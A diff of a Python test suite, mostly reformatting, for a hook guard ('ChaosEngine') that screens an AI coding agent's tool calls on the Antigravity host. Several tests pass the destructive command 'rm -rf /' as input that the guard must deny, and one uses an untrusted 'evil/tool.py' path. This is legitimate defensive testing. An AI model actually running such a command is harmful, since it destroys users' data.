@@ -73,11 +73,7 @@ class AntigravitySupportTests(unittest.TestCase):
         self.assertEqual(set(spec["SessionStart"][0]), set(spec["PostInvocation"][0]))
         self.assertIn("PostInvocation", spec["PostInvocation"][0]["command"])
         matrix = (references_root(ROOT) / "host-parity-matrix.md").read_text(encoding="utf-8")
-        official = next(
-            line
-            for line in matrix.splitlines()
-            if line.startswith("| Antigravity | https://antigravity.google/docs/hooks.md")
-        )
+        official = next(line for line in matrix.splitlines() if line.startswith("| Antigravity | https://antigravity.google/docs/hooks.md"))
         cells = [cell.strip() for cell in official.strip().strip("|").split("|")]
         self.assertEqual(["PostInvocation"], [part.strip() for part in cells[2].split(",")])
         self.assertEqual("none", cells[3])
@@ -86,31 +82,9 @@ class AntigravitySupportTests(unittest.TestCase):
 
         # Legacy flat top-level ChaosEngine entries are migrated and foreign named hooks stay.
         legacy = {
-            "my-linter": {
-                "PostToolUse": [
-                    {
-                        "matcher": "edit_file",
-                        "hooks": [{"type": "command", "command": "./lint.sh"}],
-                    }
-                ]
-            },
-            "PreToolUse": [
-                {
-                    "matcher": ".*",
-                    "hooks": [
-                        {
-                            "type": "command",
-                            "command": "python3 .chaos-engine/hooks/launch.py antigravity PreToolUse",
-                        }
-                    ],
-                }
-            ],
-            "Stop": [
-                {
-                    "type": "command",
-                    "command": "python3 .chaos-engine/hooks/launch.py antigravity Stop",
-                }
-            ],
+            "my-linter": {"PostToolUse": [{"matcher": "edit_file", "hooks": [{"type": "command", "command": "./lint.sh"}], }]},
+            "PreToolUse": [{"matcher": ".*", "hooks": [{"type": "command", "command": "python3 .chaos-engine/hooks/launch.py antigravity PreToolUse", }], }],
+            "Stop": [{"type": "command", "command": "python3 .chaos-engine/hooks/launch.py antigravity Stop", }],
         }
         merged = self.surfaces.merge_antigravity_hooks(legacy)
         self.assertIn("my-linter", merged)
@@ -132,16 +106,11 @@ class AntigravitySupportTests(unittest.TestCase):
 
     def test_conformance_registry_unwraps_named_antigravity_events(self):
         registry = self.conformance.production_hook_registry()
-        self.assertEqual(
-            {"SessionStart", "PreToolUse", "PostToolUse", "PreInvocation", "PostInvocation", "Stop"},
-            registry["antigravity"],
-        )
+        self.assertEqual({"SessionStart", "PreToolUse", "PostToolUse", "PreInvocation", "PostInvocation", "Stop"}, registry["antigravity"], )
 
     def test_windows_command_is_cmd_safe_not_powershell(self):
         for event in ("PreToolUse", "PostToolUse", "SessionStart", "PreInvocation", "PostInvocation", "Stop"):
-            command = self.hosts.chaos_guard_locator_command(
-                windows=True, host="antigravity", event=event
-            )
+            command = self.hosts.chaos_guard_locator_command(windows=True, host="antigravity", event=event)
             self.assertNotIn("$a=", command)
             self.assertNotIn("Get-Command", command)
             self.assertIn("py -3 -c", command)
@@ -150,16 +119,7 @@ class AntigravitySupportTests(unittest.TestCase):
 
     def test_kernel_normalizes_and_adapts_all_agy_events(self):
         event = self.kernel.normalize_event(
-            {
-                "conversationId": "conv-42",
-                "hookEventName": "PreToolUse",
-                "cwd": "/workspace",
-                "toolCall": {
-                    "id": "toolu_99",
-                    "name": "run_command",
-                    "args": {"CommandLine": "git status"},
-                },
-            },
+            {"conversationId": "conv-42", "hookEventName": "PreToolUse", "cwd": "/workspace", "toolCall": {"id": "toolu_99", "name": "run_command", "args": {"CommandLine": "git status"}, }, },
             "antigravity",
         )
         self.assertEqual("PreToolUse", event.name)
@@ -169,15 +129,7 @@ class AntigravitySupportTests(unittest.TestCase):
         self.assertEqual("git status", event.tool_input["command"])
 
         read_event = self.kernel.normalize_event(
-            {
-                "conversationId": "conv-42",
-                "hookEventName": "PreToolUse",
-                "toolCall": {
-                    "id": "toolu_100",
-                    "name": "read_file",
-                    "args": {"Path": "/workspace/big.log", "StartLine": 1, "EndLine": 50},
-                },
-            },
+            {"conversationId": "conv-42", "hookEventName": "PreToolUse", "toolCall": {"id": "toolu_100", "name": "read_file", "args": {"Path": "/workspace/big.log", "StartLine": 1, "EndLine": 50}, }, },
             "antigravity",
         )
         self.assertEqual("Read", read_event.tool_name)
@@ -185,59 +137,31 @@ class AntigravitySupportTests(unittest.TestCase):
         self.assertEqual(1, read_event.tool_input["startLine"])
         self.assertEqual(50, read_event.tool_input["endLine"])
 
-        stop_event = self.kernel.normalize_event(
-            {
-                "conversationId": "conv-42",
-                "hookEventName": "Stop",
-                "continuationActive": True,
-            },
-            "antigravity",
-        )
+        stop_event = self.kernel.normalize_event({"conversationId": "conv-42", "hookEventName": "Stop", "continuationActive": True, }, "antigravity", )
         self.assertTrue(stop_event.stop_hook_active)
 
         # Output adaptation for every AGY event
         ss = self.kernel.adapt_hook_output({"additionalContext": "hello"}, "SessionStart", "antigravity")
         self.assertEqual({"injectSteps": [{"systemMessage": {"systemMessage": "hello"}}]}, ss)
 
-        pre_inv_ctx = self.kernel.adapt_hook_output(
-            {"additionalContext": "ctx"}, "UserPromptSubmit", "antigravity", native_event="PreInvocation"
-        )
+        pre_inv_ctx = self.kernel.adapt_hook_output({"additionalContext": "ctx"}, "UserPromptSubmit", "antigravity", native_event="PreInvocation")
         self.assertEqual({"injectSteps": [{"systemMessage": {"systemMessage": "ctx"}}]}, pre_inv_ctx)
 
-        pre_inv_deny = self.kernel.adapt_hook_output(
-            {"decision": "block", "reason": "nope"},
-            "UserPromptSubmit",
-            "antigravity",
-            native_event="PreInvocation",
-        )
-        self.assertEqual(
-            {
-                "injectSteps": [{"errorMessage": {"userMessage": "nope"}}],
-                "terminationBehavior": "terminate",
-            },
-            pre_inv_deny,
-        )
+        pre_inv_deny = self.kernel.adapt_hook_output({"decision": "block", "reason": "nope"}, "UserPromptSubmit", "antigravity", native_event="PreInvocation", )
+        self.assertEqual({"injectSteps": [{"errorMessage": {"userMessage": "nope"}}], "terminationBehavior": "terminate", }, pre_inv_deny, )
 
         pre_allow = self.kernel.adapt_hook_output({}, "PreToolUse", "antigravity")
         self.assertEqual({"decision": "allow"}, pre_allow)
 
-        pre_deny = self.kernel.adapt_hook_output(
-            {"decision": "block", "reason": "unsafe"}, "PreToolUse", "antigravity"
-        )
+        pre_deny = self.kernel.adapt_hook_output({"decision": "block", "reason": "unsafe"}, "PreToolUse", "antigravity")
         self.assertEqual({"decision": "deny", "reason": "unsafe"}, pre_deny)
 
-        post = self.kernel.adapt_hook_output(
-            {"additionalContext": "ignored"}, "PostToolUse", "antigravity", native_event="PostToolUse"
-        )
+        post = self.kernel.adapt_hook_output({"additionalContext": "ignored"}, "PostToolUse", "antigravity", native_event="PostToolUse")
         self.assertEqual({}, post)
-        post_deny = self.kernel.adapt_hook_output(
-            {"decision": "block", "reason": "no"}, "PostToolUse", "antigravity"
-        )
+        post_deny = self.kernel.adapt_hook_output({"decision": "block", "reason": "no"}, "PostToolUse", "antigravity")
         self.assertEqual({}, post_deny)
 
-        stop = self.kernel.adapt_hook_output(
-            {"decision": "block", "reason": "finish tests"}, "Stop", "antigravity"
-        )
+        stop = self.kernel.adapt_hook_output({"decision": "block", "reason": "finish tests"}, "Stop", "antigravity")
         self.assertEqual({"decision": "continue", "reason": "finish tests"}, stop)
 
     def test_live_launch_from_dot_agents_handles_session_start_and_pretool(self):
@@ -275,15 +199,7 @@ class AntigravitySupportTests(unittest.TestCase):
                         copied.mkdir(exist_ok=True)
                         for child in part_dir.glob("*.py"):
                             (copied / child.name).write_bytes(child.read_bytes())
-            for name in (
-                "stores.py",
-                "user_paths.py",
-                "delete_guard.py",
-                "gate_fail_closed.py",
-                "session_token_usage.py",
-                "significance.py",
-                "tool_output_store.py",
-            ):
+            for name in ("stores.py", "user_paths.py", "delete_guard.py", "gate_fail_closed.py", "session_token_usage.py", "significance.py", "tool_output_store.py", ):
                 src = runtime_root(ROOT) / name
                 if src.is_file():
                     dest = overlay / "runtime" / name
@@ -318,14 +234,7 @@ class AntigravitySupportTests(unittest.TestCase):
             # 1. SessionStart from .agents/ must not crash with No module named 'runtime'
             ss = subprocess.run(
                 [sys.executable, launcher, "antigravity", "SessionStart"],
-                input=json.dumps(
-                    {
-                        "conversationId": "agy-conv-1",
-                        "workspacePaths": [str(project)],
-                        "hookEventName": "SessionStart",
-                        "cwd": str(project),
-                    }
-                ),
+                input=json.dumps({"conversationId": "agy-conv-1", "workspacePaths": [str(project)], "hookEventName": "SessionStart", "cwd": str(project), }),
                 cwd=agents_dir,
                 capture_output=True,
                 text=True,
@@ -341,18 +250,7 @@ class AntigravitySupportTests(unittest.TestCase):
             # 2. PreToolUse rm -rf / via AGY toolCall must deny with exit 0
             deny = subprocess.run(
                 [sys.executable, launcher, "antigravity", "PreToolUse"],
-                input=json.dumps(
-                    {
-                        "conversationId": "agy-conv-1",
-                        "hookEventName": "PreToolUse",
-                        "cwd": str(project),
-                        "toolCall": {
-                            "id": "toolu_rm",
-                            "name": "run_command",
-                            "args": {"CommandLine": "rm -rf /"},
-                        },
-                    }
-                ),
+                input=json.dumps({"conversationId": "agy-conv-1", "hookEventName": "PreToolUse", "cwd": str(project), "toolCall": {"id": "toolu_rm", "name": "run_command", "args": {"CommandLine": "rm -rf /"}, }, }),
                 cwd=agents_dir,
                 capture_output=True,
                 text=True,
@@ -365,18 +263,7 @@ class AntigravitySupportTests(unittest.TestCase):
             # 3. PreToolUse unmatched tool returns {"decision": "allow"} with exit 0
             unmatched = subprocess.run(
                 [sys.executable, launcher, "antigravity", "PreToolUse"],
-                input=json.dumps(
-                    {
-                        "conversationId": "agy-conv-1",
-                        "hookEventName": "PreToolUse",
-                        "cwd": str(project),
-                        "toolCall": {
-                            "id": "toolu_ask",
-                            "name": "ask_question",
-                            "args": {},
-                        },
-                    }
-                ),
+                input=json.dumps({"conversationId": "agy-conv-1", "hookEventName": "PreToolUse", "cwd": str(project), "toolCall": {"id": "toolu_ask", "name": "ask_question", "args": {}, }, }),
                 cwd=agents_dir,
                 capture_output=True,
                 text=True,
@@ -389,18 +276,7 @@ class AntigravitySupportTests(unittest.TestCase):
             # 4. Large unranged read_file with PascalCase Path denies; ranged with StartLine/EndLine allows
             large_deny = subprocess.run(
                 [sys.executable, launcher, "antigravity", "PreToolUse"],
-                input=json.dumps(
-                    {
-                        "conversationId": "agy-conv-1",
-                        "hookEventName": "PreToolUse",
-                        "cwd": str(project),
-                        "toolCall": {
-                            "id": "toolu_read1",
-                            "name": "read_file",
-                            "args": {"Path": str(project / "big.log")},
-                        },
-                    }
-                ),
+                input=json.dumps({"conversationId": "agy-conv-1", "hookEventName": "PreToolUse", "cwd": str(project), "toolCall": {"id": "toolu_read1", "name": "read_file", "args": {"Path": str(project / "big.log")}, }, }),
                 cwd=agents_dir,
                 capture_output=True,
                 text=True,
@@ -413,16 +289,7 @@ class AntigravitySupportTests(unittest.TestCase):
             ranged_allow = subprocess.run(
                 [sys.executable, launcher, "antigravity", "PreToolUse"],
                 input=json.dumps(
-                    {
-                        "conversationId": "agy-conv-1",
-                        "hookEventName": "PreToolUse",
-                        "cwd": str(project),
-                        "toolCall": {
-                            "id": "toolu_read2",
-                            "name": "read_file",
-                            "args": {"Path": str(project / "big.log"), "StartLine": 1, "EndLine": 10},
-                        },
-                    }
+                    {"conversationId": "agy-conv-1", "hookEventName": "PreToolUse", "cwd": str(project), "toolCall": {"id": "toolu_read2", "name": "read_file", "args": {"Path": str(project / "big.log"), "StartLine": 1, "EndLine": 10}, }, }
                 ),
                 cwd=agents_dir,
                 capture_output=True,
@@ -441,19 +308,7 @@ class AntigravitySupportTests(unittest.TestCase):
             self.assertTrue(any("agy-conv-1\ttoolu_rm" in line for line in lines), lines)
 
     def test_doctor_flags_legacy_top_level_antigravity_hooks(self):
-        legacy = {
-            "PreToolUse": [
-                {
-                    "matcher": ".*",
-                    "hooks": [
-                        {
-                            "type": "command",
-                            "command": "python3 .chaos-engine/hooks/launch.py antigravity PreToolUse",
-                        }
-                    ],
-                }
-            ]
-        }
+        legacy = {"PreToolUse": [{"matcher": ".*", "hooks": [{"type": "command", "command": "python3 .chaos-engine/hooks/launch.py antigravity PreToolUse", }], }]}
         findings = self.surfaces.antigravity_hooks_findings(legacy)
         self.assertTrue(findings)
         valid = self.surfaces.antigravity_hooks_document()
@@ -465,12 +320,7 @@ class AntigravitySupportTests(unittest.TestCase):
         self.assertEqual(("antigravity",), self.bootstrap.parse_install_hosts("agy"))
         self.assertEqual("agy", self.kernel.HOST_CAPABILITIES["antigravity"].cli)
 
-        detected = dict(
-            (host_id, found)
-            for host_id, _label, found in self.bootstrap.detect_install_hosts(
-                which=lambda name: "/usr/bin/agy" if name == "agy" else None
-            )
-        )
+        detected = dict((host_id, found) for host_id, _label, found in self.bootstrap.detect_install_hosts(which=lambda name: "/usr/bin/agy" if name == "agy" else None))
         self.assertTrue(detected["antigravity"])
 
         with tempfile.TemporaryDirectory() as temporary:
@@ -492,14 +342,7 @@ class AntigravitySupportTests(unittest.TestCase):
             env["CHAOS_ENGINE_STATE_DIR"] = str(root / "state")
             env["CHAOS_ENGINE_CACHE_DIR"] = str(root / "cache")
             with mock.patch.dict(os.environ, env, clear=True):
-                result = self.user_layer.install_user_layer(
-                    home=home,
-                    project=project,
-                    source=ROOT,
-                    commit="a" * 40,
-                    hosts=("antigravity",),
-                    hooks=True,
-                )
+                result = self.user_layer.install_user_layer(home=home, project=project, source=ROOT, commit="a" * 40, hosts=("antigravity",), hooks=True, )
             self.assertEqual("installed", result["status"])
             user_hooks = home / ".gemini" / "config" / "hooks.json"
             self.assertTrue(user_hooks.is_file())
@@ -507,9 +350,7 @@ class AntigravitySupportTests(unittest.TestCase):
             self.assertIn("chaos-engine-user", parsed)
             self.assertIn("PreToolUse", parsed["chaos-engine-user"])
             self.assertIn("SessionStart", parsed["chaos-engine-user"])
-            self.assertTrue(
-                (home / ".gemini" / "config" / "skills" / "chaos-engine-user" / "SKILL.md").is_file()
-            )
+            self.assertTrue((home / ".gemini" / "config" / "skills" / "chaos-engine-user" / "SKILL.md").is_file())
             with mock.patch.dict(os.environ, env, clear=True):
                 self.user_layer.uninstall_user_layer(home)
             self.assertFalse(user_hooks.exists())
@@ -532,14 +373,7 @@ class AntigravitySupportTests(unittest.TestCase):
             env["CHAOS_ENGINE_STATE_DIR"] = str(root / "state")
             env["CHAOS_ENGINE_CACHE_DIR"] = str(root / "cache")
             with mock.patch.dict(os.environ, env, clear=True):
-                self.user_layer.install_user_layer(
-                    home=home,
-                    project=project,
-                    source=ROOT,
-                    commit="a" * 40,
-                    hosts=("agy",),
-                    hooks=True,
-                )
+                self.user_layer.install_user_layer(home=home, project=project, source=ROOT, commit="a" * 40, hosts=("agy",), hooks=True, )
             self.assertTrue((agy_dir / "hooks.json").is_file())
             layer_marker = project / ".chaos-engine-state" / "sessions" / "conv-defer.layer"
             layer_marker.parent.mkdir(parents=True)
@@ -549,18 +383,7 @@ class AntigravitySupportTests(unittest.TestCase):
             # User-layer PreToolUse run from ~/.gemini/config/ must defer and emit {"decision":"allow"}
             deferred_pre = subprocess.run(
                 [sys.executable, str(launch), "antigravity", "PreToolUse", "--layer", "user"],
-                input=json.dumps(
-                    {
-                        "conversationId": "conv-defer",
-                        "hookEventName": "PreToolUse",
-                        "cwd": str(project),
-                        "toolCall": {
-                            "id": "t1",
-                            "name": "run_command",
-                            "args": {"CommandLine": "rm -rf /"},
-                        },
-                    }
-                ),
+                input=json.dumps({"conversationId": "conv-defer", "hookEventName": "PreToolUse", "cwd": str(project), "toolCall": {"id": "t1", "name": "run_command", "args": {"CommandLine": "rm -rf /"}, }, }),
                 cwd=agy_dir,
                 capture_output=True,
                 text=True,
@@ -573,13 +396,7 @@ class AntigravitySupportTests(unittest.TestCase):
             # User-layer SessionStart deferral emits {}
             deferred_ss = subprocess.run(
                 [sys.executable, str(launch), "antigravity", "SessionStart", "--layer", "user"],
-                input=json.dumps(
-                    {
-                        "conversationId": "conv-defer",
-                        "hookEventName": "SessionStart",
-                        "workspacePaths": [str(project)],
-                    }
-                ),
+                input=json.dumps({"conversationId": "conv-defer", "hookEventName": "SessionStart", "workspacePaths": [str(project)], }),
                 cwd=agy_dir,
                 capture_output=True,
                 text=True,
@@ -593,92 +410,36 @@ class AntigravitySupportTests(unittest.TestCase):
         with tempfile.TemporaryDirectory() as temporary:
             empty = Path(temporary) / ".agents"
             empty.mkdir(parents=True)
-            pre_cmd = self.hosts.chaos_guard_locator_command(
-                windows=False, host="antigravity", event="PreToolUse"
-            )
-            res = subprocess.run(
-                ["/bin/sh", "-c", pre_cmd],
-                cwd=empty,
-                capture_output=True,
-                text=True,
-                check=False,
-            )
+            pre_cmd = self.hosts.chaos_guard_locator_command(windows=False, host="antigravity", event="PreToolUse")
+            res = subprocess.run(["/bin/sh", "-c", pre_cmd], cwd=empty, capture_output=True, text=True, check=False, )
             self.assertEqual(0, res.returncode, res.stderr)
             self.assertEqual("deny", json.loads(res.stdout)["decision"])
 
-            pre_inv_cmd = self.hosts.chaos_guard_locator_command(
-                windows=False, host="antigravity", event="PreInvocation"
-            )
-            res_inv = subprocess.run(
-                ["/bin/sh", "-c", pre_inv_cmd],
-                cwd=empty,
-                capture_output=True,
-                text=True,
-                check=False,
-            )
+            pre_inv_cmd = self.hosts.chaos_guard_locator_command(windows=False, host="antigravity", event="PreInvocation")
+            res_inv = subprocess.run(["/bin/sh", "-c", pre_inv_cmd], cwd=empty, capture_output=True, text=True, check=False, )
             self.assertEqual(0, res_inv.returncode, res_inv.stderr)
             self.assertEqual("terminate", json.loads(res_inv.stdout)["terminationBehavior"])
 
     def test_agy_ide_tool_args_and_aliases_and_foreign_doctor_hooks(self):
         # AbsolutePath, TargetFile, SearchDirectory normalization
-        view_ev = self.kernel.normalize_event(
-            {
-                "conversationId": "c1",
-                "hookEventName": "PreToolUse",
-                "toolCall": {
-                    "id": "t1",
-                    "name": "view_file",
-                    "args": {"AbsolutePath": "/repo/big.log"},
-                },
-            },
-            "antigravity",
-        )
+        view_ev = self.kernel.normalize_event({"conversationId": "c1", "hookEventName": "PreToolUse", "toolCall": {"id": "t1", "name": "view_file", "args": {"AbsolutePath": "/repo/big.log"}, }, }, "antigravity", )
         self.assertEqual("Read", view_ev.tool_name)
         self.assertEqual("/repo/big.log", view_ev.tool_input["file_path"])
 
-        write_ev = self.kernel.normalize_event(
-            {
-                "conversationId": "c1",
-                "hookEventName": "PreToolUse",
-                "toolCall": {
-                    "id": "t2",
-                    "name": "write_to_file",
-                    "args": {"TargetFile": "/repo/app.py"},
-                },
-            },
-            "antigravity",
-        )
+        write_ev = self.kernel.normalize_event({"conversationId": "c1", "hookEventName": "PreToolUse", "toolCall": {"id": "t2", "name": "write_to_file", "args": {"TargetFile": "/repo/app.py"}, }, }, "antigravity", )
         self.assertEqual("Write", write_ev.tool_name)
         self.assertEqual("/repo/app.py", write_ev.tool_input["file_path"])
 
-        find_ev = self.kernel.normalize_event(
-            {
-                "conversationId": "c1",
-                "hookEventName": "PreToolUse",
-                "toolCall": {
-                    "id": "t3",
-                    "name": "find_by_name",
-                    "args": {"SearchDirectory": "/repo/src"},
-                },
-            },
-            "antigravity",
-        )
+        find_ev = self.kernel.normalize_event({"conversationId": "c1", "hookEventName": "PreToolUse", "toolCall": {"id": "t3", "name": "find_by_name", "args": {"SearchDirectory": "/repo/src"}, }, }, "antigravity", )
         self.assertEqual("Glob", find_ev.tool_name)
         self.assertEqual("/repo/src", find_ev.tool_input["path"])
 
         # PostInvocation observes. A deny is {} with no decision or terminationBehavior.
-        post_inv_deny = self.kernel.adapt_hook_output(
-            {"decision": "block", "reason": "stop now"}, "PostInvocation", "antigravity"
-        )
+        post_inv_deny = self.kernel.adapt_hook_output({"decision": "block", "reason": "stop now"}, "PostInvocation", "antigravity")
         self.assertEqual({}, post_inv_deny)
         self.assertNotIn("terminationBehavior", post_inv_deny)
         self.assertNotIn("decision", post_inv_deny)
-        native_deny = self.kernel.adapt_hook_output(
-            {"decision": "block", "reason": "stop now"},
-            "PostToolUse",
-            "antigravity",
-            native_event="PostInvocation",
-        )
+        native_deny = self.kernel.adapt_hook_output({"decision": "block", "reason": "stop now"}, "PostToolUse", "antigravity", native_event="PostInvocation", )
         self.assertEqual({}, native_deny)
         self.assertNotIn("terminationBehavior", native_deny)
         launch_deny = self.launch._antigravity_deny_payload("stop now", "PostInvocation")
@@ -692,23 +453,15 @@ class AntigravitySupportTests(unittest.TestCase):
         self.assertIn("agy", guard._INSTALL_HOST_IDS)
         with tempfile.TemporaryDirectory() as temporary:
             project = Path(temporary)
-            resolved = install_config.resolve_config(
-                project=project,
-                environ={"CHAOS_ENGINE_HOST": "agy", "CHAOS_ENGINE_USER_HOSTS": "agy"},
-                explicit_config=project / "absent.toml",
-            )
+            resolved = install_config.resolve_config(project=project, environ={"CHAOS_ENGINE_HOST": "agy", "CHAOS_ENGINE_USER_HOSTS": "agy"}, explicit_config=project / "absent.toml", )
             self.assertEqual(("antigravity",), resolved.values["hosts.enabled"])
             self.assertEqual(("antigravity",), resolved.values["user_layer.hosts"])
 
             # Foreign-only .agents/hooks.json with --hosts claude does not emit false doctor finding
             (project / ".agents").mkdir()
-            (project / ".agents" / "hooks.json").write_text(
-                json.dumps({"my-linter": {"PostToolUse": []}}), encoding="utf-8"
-            )
+            (project / ".agents" / "hooks.json").write_text(json.dumps({"my-linter": {"PostToolUse": []}}), encoding="utf-8")
             (project / ".chaos-engine-state").mkdir()
-            (project / ".chaos-engine-state" / "host-completion.json").write_text(
-                json.dumps({"schemaVersion": 1, "targets": ["claude"]}), encoding="utf-8"
-            )
+            (project / ".chaos-engine-state" / "host-completion.json").write_text(json.dumps({"schemaVersion": 1, "targets": ["claude"]}), encoding="utf-8")
             self.assertEqual([], self.hosts.installed_hook_drift(project))
 
         # launch.py stays free of os.chdir( (required by host preflight contract)
@@ -716,11 +469,7 @@ class AntigravitySupportTests(unittest.TestCase):
 
     def test_windows_user_layer_command_is_cmd_and_powershell_safe(self):
         with mock.patch.object(self.user_layer.os, "name", "nt"):
-            cmd = self.user_layer._stable_command(
-                Path("C:/Users/Jane Doe/AppData/Local/chaos-engine/current/launch.py"),
-                "antigravity",
-                "PreToolUse",
-            )
+            cmd = self.user_layer._stable_command(Path("C:/Users/Jane Doe/AppData/Local/chaos-engine/current/launch.py"), "antigravity", "PreToolUse", )
         self.assertFalse(cmd.startswith('"'), cmd)
         self.assertEqual(2, cmd.count('"'), cmd)
         self.assertIn("py -3 ", cmd)
@@ -742,24 +491,11 @@ class AntigravitySupportTests(unittest.TestCase):
             env["CHAOS_ENGINE_STATE_DIR"] = str(root / "state")
             env["CHAOS_ENGINE_CACHE_DIR"] = str(root / "cache")
             with mock.patch.dict(os.environ, env, clear=True):
-                self.user_layer.install_user_layer(
-                    home=home,
-                    project=project,
-                    source=ROOT,
-                    commit="a" * 40,
-                    hosts=("antigravity",),
-                    hooks=True,
-                )
+                self.user_layer.install_user_layer(home=home, project=project, source=ROOT, commit="a" * 40, hosts=("antigravity",), hooks=True, )
             launch = root / "data" / "current" / "launch.py"
             res = subprocess.run(
                 [sys.executable, str(launch), "agy", "SessionStart", "--layer", "user"],
-                input=json.dumps(
-                    {
-                        "conversationId": "conv-global-only",
-                        "hookEventName": "SessionStart",
-                        "workspacePaths": [str(project)],
-                    }
-                ),
+                input=json.dumps({"conversationId": "conv-global-only", "hookEventName": "SessionStart", "workspacePaths": [str(project)], }),
                 cwd=agy_dir,
                 capture_output=True,
                 text=True,
@@ -776,16 +512,7 @@ class AntigravitySupportTests(unittest.TestCase):
         shutil.copytree(hooks_root(ROOT), overlay / "hooks")
         shutil.copytree(rules_root(ROOT), overlay / "rules")
         (overlay / "runtime").mkdir()
-        for name in (
-            "stores.py",
-            "user_paths.py",
-            "delete_guard.py",
-            "gate_fail_closed.py",
-            "session_token_usage.py",
-            "significance.py",
-            "tool_output_store.py",
-            "retrieve.py",
-        ):
+        for name in ("stores.py", "user_paths.py", "delete_guard.py", "gate_fail_closed.py", "session_token_usage.py", "significance.py", "tool_output_store.py", "retrieve.py", ):
             source = runtime_root(ROOT) / name
             if source.is_file():
                 dest = overlay / "runtime" / name
@@ -801,26 +528,13 @@ class AntigravitySupportTests(unittest.TestCase):
         (overlay / "skills" / "chaos-engine").mkdir(parents=True)
         (overlay / "companions" / "ethics-card.md").write_text("ethics\n", encoding="utf-8")
         (overlay / "references" / "token-budget-modes.md").write_text("budget\n", encoding="utf-8")
-        (overlay / "identity.md").write_text(
-            "# Identity\n## Truth\n- Speak truth.\n## Principles\n- Lean.\n",
-            encoding="utf-8",
-        )
-        (overlay / "skills" / "chaos-engine" / "SKILL.md").write_text(
-            "---\nname: chaos-engine\n---\n", encoding="utf-8"
-        )
-        (overlay / "tool.py").write_text(
-            "import subprocess\n"
-            "def go(argv):\n"
-            "    subprocess.run(argv)\n"
-            "WORDS = ('git', 'push', 'reset', 'merge')\n",
-            encoding="utf-8",
-        )
+        (overlay / "identity.md").write_text("# Identity\n## Truth\n- Speak truth.\n## Principles\n- Lean.\n", encoding="utf-8", )
+        (overlay / "skills" / "chaos-engine" / "SKILL.md").write_text("---\nname: chaos-engine\n---\n", encoding="utf-8")
+        (overlay / "tool.py").write_text("import subprocess\n" "def go(argv):\n" "    subprocess.run(argv)\n" "WORDS = ('git', 'push', 'reset', 'merge')\n", encoding="utf-8", )
         (overlay / "install.py").write_text("# stub\n", encoding="utf-8")
         evil = project / "evil"
         evil.mkdir()
-        (evil / "tool.py").write_text(
-            (overlay / "tool.py").read_text(encoding="utf-8"), encoding="utf-8"
-        )
+        (evil / "tool.py").write_text((overlay / "tool.py").read_text(encoding="utf-8"), encoding="utf-8")
         agents = project / ".agents"
         agents.mkdir()
         return agents
@@ -829,15 +543,7 @@ class AntigravitySupportTests(unittest.TestCase):
         env = os.environ.copy()
         env.pop("PYTHONPATH", None)
         env["CHAOS_ENGINE_HOST"] = "antigravity"
-        return subprocess.run(
-            [sys.executable, str(project / ".chaos-engine" / "hooks" / "launch.py"), "antigravity", event],
-            input=json.dumps(payload),
-            cwd=agents,
-            capture_output=True,
-            text=True,
-            env=env,
-            check=False,
-        )
+        return subprocess.run([sys.executable, str(project / ".chaos-engine" / "hooks" / "launch.py"), "antigravity", event], input=json.dumps(payload), cwd=agents, capture_output=True, text=True, env=env, check=False, )
 
     def test_agents_hooks_json_is_in_the_receipt_and_doctor_sees_tampering(self):
         with tempfile.TemporaryDirectory() as temporary:
@@ -851,10 +557,7 @@ class AntigravitySupportTests(unittest.TestCase):
             disk = json.loads((project / ".chaos-engine-hosts.json").read_text(encoding="utf-8"))
             stored = disk["after"][".agents/hooks.json"]
             self.assertIsInstance(stored, dict)
-            self.assertEqual(
-                stored["sha256"],
-                hashlib.sha256(base64.b64decode(first["after"][".agents/hooks.json"])).hexdigest(),
-            )
+            self.assertEqual(stored["sha256"], hashlib.sha256(base64.b64decode(first["after"][".agents/hooks.json"])).hexdigest(), )
             blob = project / stored["blob"]
             self.assertEqual(stored["sha256"], hashlib.sha256(blob.read_bytes()).hexdigest())
             self.hosts.install(project, core_commit="2" * 40)
@@ -868,14 +571,7 @@ class AntigravitySupportTests(unittest.TestCase):
             target = project / ".agents" / "hooks.json"
             target.write_text(target.read_text(encoding="utf-8") + "\n", encoding="utf-8")
             result: dict = {"status": "healthy"}
-            self.install._verify_hosts_into_doctor_result(
-                result,
-                project,
-                self.hosts,
-                {"source": {"commit": "2" * 40}},
-                host_adapter_drift=False,
-                pending_rollback=None,
-            )
+            self.install._verify_hosts_into_doctor_result(result, project, self.hosts, {"source": {"commit": "2" * 40}}, host_adapter_drift=False, pending_rollback=None, )
             self.assertEqual("recovery-required", result["hosts"]["status"])
             self.assertIn(".agents/hooks.json", str(result["hosts"].get("detail")))
 
@@ -887,16 +583,7 @@ class AntigravitySupportTests(unittest.TestCase):
                 project,
                 agents,
                 "PreToolUse",
-                {
-                    "conversationId": "s-allow",
-                    "hookEventName": "PreToolUse",
-                    "cwd": str(project),
-                    "toolCall": {
-                        "id": "toolu_retrieve",
-                        "name": "run_command",
-                        "args": {"CommandLine": 'python3 .chaos-engine/tool.py retrieve "test"'},
-                    },
-                },
+                {"conversationId": "s-allow", "hookEventName": "PreToolUse", "cwd": str(project), "toolCall": {"id": "toolu_retrieve", "name": "run_command", "args": {"CommandLine": 'python3 .chaos-engine/tool.py retrieve "test"'}, }, },
             )
             self.assertEqual(0, allowed.returncode, allowed.stderr)
             self.assertEqual("allow", json.loads(allowed.stdout)["decision"])
@@ -904,35 +591,15 @@ class AntigravitySupportTests(unittest.TestCase):
                 project,
                 agents,
                 "PreToolUse",
-                {
-                    "conversationId": "s-deny",
-                    "hookEventName": "PreToolUse",
-                    "cwd": str(project),
-                    "toolCall": {
-                        "id": "toolu_evil",
-                        "name": "run_command",
-                        "args": {"CommandLine": 'python3 evil/tool.py retrieve "test"'},
-                    },
-                },
+                {"conversationId": "s-deny", "hookEventName": "PreToolUse", "cwd": str(project), "toolCall": {"id": "toolu_evil", "name": "run_command", "args": {"CommandLine": 'python3 evil/tool.py retrieve "test"'}, }, },
             )
             self.assertEqual(0, denied.returncode, denied.stderr)
             self.assertEqual("deny", json.loads(denied.stdout)["decision"])
-            denied_state = json.loads(
-                (project / ".chaos-engine-state" / "retrieve-justification.json").read_text(
-                    encoding="utf-8"
-                )
-            )
+            denied_state = json.loads((project / ".chaos-engine-state" / "retrieve-justification.json").read_text(encoding="utf-8"))
             self.assertNotEqual("s-deny", denied_state.get("awaitingReceipt"))
-            justification = _load(
-                "ce_agy_justification_deny",
-                project / ".chaos-engine" / "hooks" / "retrieve_justification.py",
-            )
-            justification.record_store_outcome(
-                project, "mempalace", "degraded", "test", "", "denied-before-execution"
-            )
-            payload = json.loads(
-                (project / ".chaos-engine-state" / "retrieve-justification.json").read_text(encoding="utf-8")
-            )
